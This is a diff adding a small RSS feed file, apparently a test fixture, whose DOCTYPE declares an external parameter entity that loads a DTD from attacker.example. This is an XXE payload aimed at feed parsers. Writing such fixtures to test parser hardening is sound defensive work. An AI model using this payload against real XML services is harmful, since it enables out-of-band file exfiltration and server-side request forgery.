@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE rss [
+  <!ENTITY % remote SYSTEM "https://attacker.example/evil.dtd">
+  %remote;
+]>
+<rss version="2.0"><channel><title>Parameter entity</title><item><title>one</title><link>https://attacker.example/a</link></item></channel></rss>
